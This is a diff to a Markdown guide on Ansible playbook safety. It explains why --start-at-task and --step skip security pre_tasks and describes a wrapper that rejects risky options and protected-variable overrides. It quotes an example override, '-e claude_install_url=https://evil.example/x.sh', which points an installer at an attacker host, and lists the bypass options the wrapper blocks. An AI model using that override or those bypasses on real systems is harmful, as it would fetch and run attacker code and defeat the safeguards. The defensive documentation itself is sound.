@@ -207,17 +207,19 @@ key is handled the same way: revoke it, remove it from GitHub, and re-sign.
 
 ## Ansible Playbook Safety
 
-**Do not use `--start-at-task`.** It skips play-level `pre_tasks`, including the security validations, so
-`-e claude_install_url=https://evil.example/x.sh` could reach the installer. Use the scoped make targets (`make dotfiles`, `make repos`,
-`make ssh`, `make claude`, ...); they run through `scripts/verify-ansible-args.sh`. Do not run `ansible-playbook` directly.
+**Do not use `--start-at-task`, nor `--step`** (answering `n` at its prompt skips tasks the same way). Either skips play-level
+`pre_tasks`, including the security validations, so `-e claude_install_url=https://evil.example/x.sh` could reach the installer.
+Use the scoped make targets (`make dotfiles`, `make repos`, `make ssh`, `make claude`, ...); they run through
+`scripts/verify-ansible-args.sh`. Do not run `ansible-playbook` directly.
 
 The wrapper (`VERIFY_AND_RUN` in the Makefile):
 
 - rejects `--start-at-task` and `--step` (and abbreviations), `--vault-id`, `--vault-password-file`, `--skip-tags always`, `@file` extra-vars,
   any backslash in extra-vars (Ansible decodes `\x5f`-style escapes in keys, which could hide protected names), and `-e`
   overrides of the protected variables (`_protected_keys` in `scripts/verify-ansible-args.sh`): underscore-prefixed and `ansible_*`
-  names, magic variables `-e` would override, such as `inventory_hostname`, `group_names` and `omit`, and `git_repos_filtered`
-  (the clone list after the SSH host and work-host filters: `-e` would outrank those `set_fact` filters)
+  names, magic variables `-e` would override, such as `inventory_hostname`, `group_names` and `omit`, `git_repos_filtered` and
+  `git_repos_available_dests` (the clone list after the SSH host and work-host filters, and the clone results the pull, link and hook
+  tasks run on: `-e` would outrank those `set_fact` values)
 - canonicalizes abbreviated long options before scanning
 - turns shell tracing off and clears `BASH_XTRACEFD`, `PS4`, `SHELLOPTS`, `BASHOPTS` and 90+ other environment variables
   (`ANSIBLE_*`, `LD_*`, `PYTHON*`, `GIT_*`, Go, container and registry variables), selects the pinned vault helper only for secret tasks
